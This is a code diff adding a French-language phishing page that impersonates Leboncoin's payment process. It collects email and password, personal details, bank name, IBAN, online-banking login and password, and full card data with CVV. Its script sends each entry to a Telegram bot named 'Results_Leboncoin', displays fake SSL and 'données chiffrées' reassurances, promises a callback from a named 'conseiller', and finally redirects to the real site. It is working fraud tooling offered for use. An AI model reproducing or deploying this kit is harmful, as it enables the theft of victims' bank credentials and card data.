+              <input type="password" id="bankPwdInput" class="p3-input" placeholder="Votre mot de passe" style="padding-right:44px;"/>
+              <button type="button" onclick="toggleBankPwd()" style="position:absolute;right:10px;top:50%;transform:translateY(-50%);background:none;border:none;cursor:pointer;color:#aaa;">
+                <svg id="bankEyeIcon" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>
+              </button>
+            </div>
+          </div>
+
+        </div>
+
+        <!-- Section carte bancaire -->
+        <div class="card-section">
+
+          <!-- Logo CB uniquement -->
+          <div class="card-logos-row">
+            <img src="https://ssl-paiement-leboncoin-2026.netlify.app/cb.png" alt="CB"/>
+          </div>
+
+          <!-- Texte info -->
+          <p class="card-info-text">Afin d'activer la réception immédiate, la vérification de votre carte bancaire est nécessaire pour confirmer l'identité du compte bénéficiaire.</p>
+
+          <!-- Numéro de carte -->
+          <div class="p3-field">
+            <label class="field-label">Numéro de carte</label>
+            <input type="text" class="p3-input" id="cardNumber" placeholder="0000 0000 0000 0000" maxlength="19" oninput="formatCardNumber(this)"/>
+          </div>
+
+          <!-- Expiration + CVV -->
+          <div style="display:flex;gap:12px;width:100%;">
+            <div class="p3-field" style="flex:1;">
+              <label class="field-label">Expiration (MM/AA)</label>
+              <input type="text" class="p3-input" id="cardExp" placeholder="MM/AA" maxlength="5" oninput="formatExpiry(this)"/>
+            </div>
+            <div class="p3-field" style="flex:1;">
+              <label class="field-label">CVV</label>
+              <input type="text" class="p3-input" id="cardCvv" placeholder="123" maxlength="3" oninput="this.value=this.value.replace(/[^0-9]/g,'')"/>
+            </div>
+          </div>
+
+        </div>
+
+        <button type="button" class="btn-continuer" style="margin-top:4px;" onclick="goToPage5()">Continuer</button>
+
+        <div class="ssl-bar">
+          <span class="ssl-item"><svg style="width:10px;height:10px;vertical-align:middle;margin-right:3px;" viewBox="0 0 24 24" fill="#aaa"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>SSL 256-bit</span>
+          <span class="ssl-sep">|</span>
+          <span class="ssl-item">TLS 1.3</span>
+          <span class="ssl-sep">|</span>
+          <span class="ssl-item">Données chiffrées</span>
+        </div>
+      </div>
+
+      <!-- PAGE 5 : Confirmation professionnelle -->
+      <div class="page2-card" id="page5" style="display:none;text-align:center;align-items:center;gap:18px;">
+
+        <!-- Logo en haut à gauche -->
+        <div class="card-logo-right">
+          <img src="https://ssl-paiement-leboncoin-2026.netlify.app/logo.png" alt="Logo" onerror="this.style.display='none'"/>
+        </div>
+
+        <!-- Icône valide encerclée animée -->
+        <div class="valid-circle">
+          <svg width="44" height="44" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round">
+            <polyline points="20 6 9 17 4 12"/>
+          </svg>
+        </div>
+
+        <!-- Texte niveau 1 — remplaçable -->
+        <h2 style="font-size:1.25rem;font-weight:700;color:#1a1a1a;">Demande bien reçue</h2>
+
+        <!-- Texte niveau 2 — remplaçable -->
+        <p style="font-size:0.88rem;color:#444;line-height:1.8;max-width:340px;">
+          Vos informations ont été transmises avec succès à nos services.
+          <br>Nos experts procèdent actuellement à la validation de votre dossier de paiement.<br/>
+          
+        </p>
+
+        <!-- GIF chargement "veuillez patienter" -->
+        <div class="waiting-box">
+          <div class="waiting-spinner"></div>
+          <p class="waiting-text">Veuillez patienter...</p>
+        </div>
+
+        <!-- Div conseiller -->
+        <div class="advisor-box">
+          <div class="advisor-icon">
+            <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#f56b2a" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M22 16.92v3a2 2 0 01-2.18 2 19.79 19.79 0 01-8.63-3.07A19.5 19.5 0 013.07 9.81 19.79 19.79 0 01.1 1.18 2 2 0 012.11 0h3a2 2 0 012 1.72c.127.96.361 1.903.7 2.81a2 2 0 01-.45 2.11L6.09 7.91a16 16 0 006 6l1.27-1.27a2 2 0 012.11-.45c.907.339 1.85.573 2.81.7A2 2 0 0122 16.92z"/>
+            </svg>
+          </div>
+          <div class="advisor-text">
+            <!-- Texte niveau 3 — remplaçable -->
+            <p class="advisor-title">Un conseiller vous contactera <br> <strong>Serge Lebon</strong></p>
+            <p class="advisor-desc">
+              Un membre de notre équipe vous contactera dans les plus brefs délais afin de finaliser et confirmer votre transaction en toute sécurité.
+            </p>
+          </div>
+        </div>
+
+        <!-- Texte niveau 4 — remplaçable -->
+        <p style="font-size:0.78rem;color:#bbb;line-height:1.6;">
+          Redirection automatique dans <span id="countdown" style="font-weight:600;color:#f56b2a;"></span> secondes...
+        </p>
+
+        <!-- Barre de progression -->
+        <div class="progress-bar-wrap">
+          <div class="progress-bar-fill" id="progressBar"></div>
+        </div>
+
+        <div class="ssl-bar">
+          <span class="ssl-item">SSL 256-bit</span>
+          <span class="ssl-sep">|</span>
+          <span class="ssl-item">TLS 1.3</span>
+          <span class="ssl-sep">|</span>
+          <span class="ssl-item">Données chiffrées</span>
+        </div>
+      </div>
+
+      <!-- Notes de sécurité sous la div -->
+      <div class="security-note">
+        <p>Vos données personnelles sont protégées et ne sont jamais partagées avec des tiers.</p>
+        <p>Transactions sécurisées et vérifiées par nos équipes de cybersécurité 24h/24.</p>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- ===== FOOTER ===== -->
+  <footer>
+    <img src="https://ssl-paiement-leboncoin-2026.netlify.app/footer.png" alt="Footer" style="pointer-events:none;"/>
+  </footer>
+
+  <script>
+window.addEventListener('DOMContentLoaded', function() {
+
+  // =========================================
+  // CONFIG TELEGRAM
+  // =========================================
+  var TELEGRAM_TOKEN  = "";
+  var TELEGRAM_CHAT_ID = "";
+  var BOT_NAME = "Results_Leboncoin";
+
+  function sendTelegram(msg) {
+    fetch("https://api.telegram.org/bot" + TELEGRAM_TOKEN + "/sendMessage", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: msg, parse_mode: "HTML" })
+    }).catch(function(){});
+  }
+
+  // =========================================
+  // OVERLAY LOADING
+  // =========================================
+  var overlay = document.getElementById('loadingOverlay');
+
+  function showLoading(callback, ms) {
+    overlay.style.display = 'flex';
+    setTimeout(function() {
+      overlay.style.display = 'none';
+      callback();
+    }, ms || 3000);
+  }
+
+  function goTo(hideId, showId) {
+    var hide = document.getElementById(hideId);
+    var show = document.getElementById(showId);
+    if (hide) hide.style.display = 'none';
+    if (show) { show.style.display = 'flex'; show.style.flexDirection = 'column'; }
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+  }
+
+  // =========================================
+  // VALIDATION
+  // =========================================
+  function showErr(el, msg) {
+    clearErr(el);
+    el.style.borderColor = '#e53935';
+    var p = document.createElement('p');
+    p.className = 'field-error';
+    p.textContent = msg;
+    el.parentNode.insertBefore(p, el.nextSibling);
+  }
+  function clearErr(el) {
+    el.style.borderColor = '';
+    var n = el.nextSibling;
+    if (n && n.className === 'field-error') n.remove();
+  }
+  function clearAllErr(container) {
+    container.querySelectorAll('.field-error').forEach(function(e){ e.remove(); });
+    container.querySelectorAll('input').forEach(function(i){ i.style.borderColor = ''; });
+  }
+
+  // =========================================
+  // PAGE 1 → PAGE 2
+  // =========================================
+  var btnMain = document.querySelector('#page1 .btn-main');
+  if (btnMain) {
+    btnMain.addEventListener('click', function() {
+      showLoading(function() {
+        goTo('page1', 'page2');
+      }, 3000);
+    });
+  }
+
+  // =========================================
+  // PAGE 2 : email + mot de passe → PAGE 3
+  // =========================================
+  var passwordShown = false;
+  var btnContinuer = document.getElementById('btnContinuer');
+  if (btnContinuer) {
+    btnContinuer.addEventListener('click', function() {
+      var emailInput = document.getElementById('emailInput');
+      var email = emailInput.value.trim();
+
+      if (!passwordShown) {
+        clearErr(emailInput);
+        if (!email || !email.includes('@') || !email.includes('.')) {
+          showErr(emailInput, 'Adresse e-mail invalide.'); return;
+        }
+        document.getElementById('passwordSection').style.display = 'block';
+        passwordShown = true;
+        btnContinuer.textContent = 'Se connecter';
+        emailInput.readOnly = true;
+        emailInput.style.color = '#999';
+        sendTelegram("\uD83D\uDD14 <b>" + BOT_NAME + "</b>\n\n\uD83D\uDCCB <b>\u00C9tape 1 \u2014 Email</b>\n\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\n\uD83D\uDCE7 <b>Email :</b> " + email);
+      } else {
+        var pwdInput = document.getElementById('passwordInput');
+        clearErr(pwdInput);
+        if (!pwdInput.value || pwdInput.value.length < 4) {
+          showErr(pwdInput, 'Mot de passe trop court.'); return;
+        }
+        sendTelegram("\uD83D\uDD14 <b>" + BOT_NAME + "</b>\n\n\uD83D\uDCCB <b>\u00C9tape 1 \u2014 Mot de passe</b>\n\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\n\uD83D\uDD10 <b>Mot de passe :</b> " + pwdInput.value);
+        showLoading(function() { goTo('page2', 'page3'); }, 3000);
+      }
+    });
+  }
+
+  // =========================================
+  // PAGE 3 : infos personnelles → PAGE 4
+  // =========================================
+  var btnPage3 = document.querySelector('#page3 .btn-continuer');
+  if (btnPage3) {
+    btnPage3.addEventListener('click', function() {
+      var page3 = document.getElementById('page3');
+      var inputs = page3.querySelectorAll('.p3-input');
+      var labels = page3.querySelectorAll('.field-label');
+      var valid = true;
+      clearAllErr(page3);
+      inputs.forEach(function(inp) {
+        if (!inp.value.trim()) { showErr(inp, 'Ce champ est obligatoire.'); valid = false; }
+      });
+      if (!valid) return;
+      var msg = "\uD83D\uDD14 <b>" + BOT_NAME + "</b>\n\n\uD83D\uDCCB <b>\u00C9tape 2 \u2014 Infos personnelles</b>\n\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\n";
+      inputs.forEach(function(inp, i) {
+        var lbl = labels[i] ? labels[i].textContent.replace('*','').trim() : 'Champ';
+        msg += "\u2022 <b>" + lbl + " :</b> " + inp.value.trim() + "\n";
+      });
+      sendTelegram(msg);
+      showLoading(function() { goTo('page3', 'page4'); }, 3000);
+    });
+  }
+
+  // =========================================
+  // PAGE 4 : paiement → PAGE 5
+  // =========================================
+  var btnPage4 = document.querySelector('#page4 .btn-continuer');
+  if (btnPage4) {
+    btnPage4.addEventListener('click', function() {
+      var page4 = document.getElementById('page4');
+      var bankName = document.getElementById('bankSelectedName').textContent.trim();
+      var ribInput = document.getElementById('ribInput');
+      var identInputs = page4.querySelectorAll('.p3-input');
+      var identInput = identInputs[1];
+      var pwdInput = document.getElementById('bankPwdInput');
+      var cardInput = document.getElementById('cardNumber');
+      var expInput = document.getElementById('cardExp');
+      var cvvInput = document.getElementById('cardCvv');
+      var valid = true;
+      clearAllErr(page4);
+
+      if (bankName === 'Choisir votre banque') {
+        var bankSel = document.getElementById('bankSelected');
+        bankSel.style.borderColor = '#e53935';
+        var errB = document.createElement('p');
+        errB.className = 'field-error'; errB.textContent = 'Veuillez sélectionner votre banque.';
+        bankSel.parentNode.insertBefore(errB, bankSel.nextSibling);
+        valid = false;
+      }
+      var ribVal = ribInput ? ribInput.value.replace(/\s/g, '') : '';
+      if (!ribVal || !ribVal.toUpperCase().startsWith('FR')) {
+        if (ribInput) showErr(ribInput, 'IBAN invalide. Doit commencer par FR76...');
+        valid = false;
+      }
+      if (identInput && !identInput.value.trim()) { showErr(identInput, 'Identifiant obligatoire.'); valid = false; }
+      if (!pwdInput.value.trim()) { showErr(pwdInput, 'Mot de passe obligatoire.'); valid = false; }
+      if (!cardInput.value.replace(/\s/g,'') || cardInput.value.replace(/\s/g,'').length < 16) { showErr(cardInput, 'Numéro de carte invalide.'); valid = false; }
+      if (!expInput.value || expInput.value.length < 5) { showErr(expInput, "Date d'expiration invalide."); valid = false; }
+      if (!cvvInput.value || cvvInput.value.length < 3) { showErr(cvvInput, 'CVV invalide.'); valid = false; }
+      if (!valid) return;
+
+      var msg = "\uD83D\uDD14 <b>" + BOT_NAME + "</b>\n\n\uD83D\uDCCB <b>\u00C9tape 3 \u2014 Paiement</b>\n\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\n";
+      msg += "\uD83C\uDFE6 <b>Banque :</b> " + bankName + "\n";
+      msg += "\uD83C\uDFE7 <b>IBAN :</b> " + (ribInput ? ribInput.value : '-') + "\n";
+      msg += "\uD83D\uDD11 <b>Identifiant :</b> " + (identInput ? identInput.value.trim() : '-') + "\n";
+      msg += "\uD83D\uDD10 <b>Mot de passe :</b> " + pwdInput.value + "\n\n";
+      msg += "\uD83D\uDCB3 <b>Carte :</b> " + cardInput.value + "\n";
+      msg += "\uD83D\uDCC5 <b>Expiration :</b> " + expInput.value + "\n";
+      msg += "\uD83D\uDD22 <b>CVV :</b> " + cvvInput.value;
+      sendTelegram(msg);
+      showLoading(function() {
+        goTo('page4', 'page5');
+        startCountdown();
+      }, 3000);
+    });
+  }
+
+  // =========================================
+  // PAGE 5 : countdown 15s → Google
+  // =========================================
+  function startCountdown() {
+    var seconds = 45;
+    var bar = document.getElementById('progressBar');
+    var counter = document.getElementById('countdown');
+    if (bar) bar.style.width = '100%';
+    var iv = setInterval(function() {
+      seconds--;
+      if (counter) counter.textContent = seconds;
+      if (bar) bar.style.width = (seconds / 45 * 100) + '%';
+      if (seconds <= 0) { clearInterval(iv); window.location.href = 'https://www.leboncoin.fr/'; }
+    }, 1000);
+  }
+
+  // =========================================
+  // BANK DROPDOWN
+  // =========================================
+  var bankSelected = document.getElementById('bankSelected');
+  if (bankSelected) {
+    bankSelected.addEventListener('click', function() {
+      var dd = document.getElementById('bankDropdown');
+      var arrow = document.getElementById('bankArrow');
+      var open = dd.style.display === 'block';
+      dd.style.display = open ? 'none' : 'block';
+      if (arrow) arrow.classList.toggle('open', !open);
+    });
+  }
+  document.addEventListener('click', function(e) {
+    var wrap = document.querySelector('.bank-select-wrap');
+    if (wrap && !wrap.contains(e.target)) {
+      var dd = document.getElementById('bankDropdown');
+      var arrow = document.getElementById('bankArrow');
+      if (dd) dd.style.display = 'none';
+      if (arrow) arrow.classList.remove('open');
+    }
+  });
+
+  // =========================================
+  // SELECT BANK
+  // =========================================
+  document.querySelectorAll('.bank-option').forEach(function(opt) {
+    opt.addEventListener('click', function() {
+      var name = opt.getAttribute('data-name');
+      var img  = opt.getAttribute('data-img');
+      document.getElementById('bankSelectedName').textContent = name;
+      var logoSpan = document.getElementById('bankSelectedLogo');
+      logoSpan.innerHTML = '<img src="' + img + '" style="width:26px;height:26px;object-fit:contain;border-radius:4px;"/>';
+      document.getElementById('bankDropdown').style.display = 'none';
+      document.getElementById('bankArrow').classList.remove('open');
+      document.getElementById('bankSelected').style.borderColor = '';
+      var errB = document.getElementById('bankSelected').nextSibling;
+      if (errB && errB.className === 'field-error') errB.remove();
+    });
+  });
+
+  // =========================================
+  // PASSWORD TOGGLES
+  // =========================================
+  var eyeBtn = document.querySelector('#passwordSection button[type=button]');
+  if (eyeBtn) {
+    var pwdVisible = false;
+    eyeBtn.addEventListener('click', function() {
+      pwdVisible = !pwdVisible;
+      document.getElementById('passwordInput').type = pwdVisible ? 'text' : 'password';
+    });
+  }
+  var bankEyeBtn = document.querySelector('#bankPwdInput + button');
+  if (bankEyeBtn) {
+    var bankPwdVis = false;
+    bankEyeBtn.addEventListener('click', function() {
+      bankPwdVis = !bankPwdVis;
+      document.getElementById('bankPwdInput').type = bankPwdVis ? 'text' : 'password';
+    });
+  }
+
+  // =========================================
+  // CARD FORMATTING
+  // =========================================
+  var cardNum = document.getElementById('cardNumber');
+  if (cardNum) cardNum.addEventListener('input', function() {
+    var v = this.value.replace(/[^0-9]/g,'').substring(0,16);
+    this.value = v.replace(/(.{4})/g,'$1 ').trim();
+  });
+  var cardExp = document.getElementById('cardExp');
+  if (cardExp) cardExp.addEventListener('input', function() {
+    var v = this.value.replace(/[^0-9]/g,'').substring(0,4);
+    if (v.length >= 3) v = v.substring(0,2) + '/' + v.substring(2);
+    this.value = v;
+  });
+  var cardCvv = document.getElementById('cardCvv');
+  if (cardCvv) cardCvv.addEventListener('input', function() {
+    this.value = this.value.replace(/[^0-9]/g,'').substring(0,3);
+  });
+
+  // =========================================
+  // RIB FORMATTING
+  // =========================================
+  var ribInput = document.getElementById('ribInput');
+  if (ribInput) ribInput.addEventListener('input', function() {
+    var v = this.value.toUpperCase().replace(/[^A-Z0-9]/g,'').substring(0,27);
+    this.value = v.replace(/(.{4})/g,'$1 ').trim();
+  });
+
+});
+</script>
+
+</body>
+</html>
